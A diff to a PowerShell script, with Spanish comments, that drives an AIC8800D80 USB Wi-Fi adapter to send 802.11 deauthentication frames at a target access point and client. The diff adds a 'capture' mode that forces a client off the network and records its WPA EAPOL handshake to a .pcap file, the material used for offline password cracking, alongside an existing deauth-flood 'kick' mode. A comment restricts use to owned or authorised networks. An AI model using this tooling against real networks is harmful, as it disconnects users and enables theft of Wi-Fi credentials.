@@ -1,6 +1,6 @@
 # aic_deauth.ps1 — E0-32. Deauth AIC8800D80 por WinUSB con rebind reversible.
 # Auto-eleva (UAC). Log absoluto. Restaura siempre vendor aicusbwifi/oem410.inf.
-# SIN FIRMWARE(8). SIN Kali. Solo redes propias/autorizadas.
+# SIN FIRMWARE(8). Solo redes propias/autorizadas.
 param(
     [Parameter(Mandatory=$true)] [string]$Bssid,
     [Parameter(Mandatory=$true)] [int]$Freq,
@@ -8,6 +8,8 @@ param(
     [int]$FloodSecs = 10,
     [int]$Reason = 1,
     [int]$TailSecs = 10,
+    [int]$Count = 5,
+    [string]$Pcap = '',
     [string]$Mode = 'kick',
     [string]$InstanceId = 'USB\VID_A69C&PID_8D83\20220103',
     [string]$VendorService = 'aicusbwifi',
@@ -92,6 +94,11 @@ try {
         # read-only: escanea clientes, NO transmite (count=0)
         $scanSecs = [Math]::Max(1,$FloodSecs); $obs = [Math]::Max(1,$TailSecs)
         $args = @('aic_deauth_client', $Bssid, "$Freq", "$scanSecs", "0", "$obs")
+    } elseif ($Mode -eq 'capture') {
+        # D-13: deauth (count>0) + captura EAPOL a .pcap (arg 11).
+        # Sin -Client: descubre el cliente del AP en el scan (universal).
+        $scanSecs = [Math]::Max(1,$FloodSecs); $obs = [Math]::Max(1,$TailSecs)
+        $args = @('aic_deauth_client', $Bssid, "$Freq", "$scanSecs", "$Count", "$obs", 'fixed', $Client, 'vifmac', "$Reason", $Pcap)
     } else {
         if (-not $Client) { throw "Mode kick requiere -Client MAC" }
         $args = @('aic_kick_flood', $Bssid, "$Freq", $Client, "$FloodSecs", "$Reason", "$TailSecs")
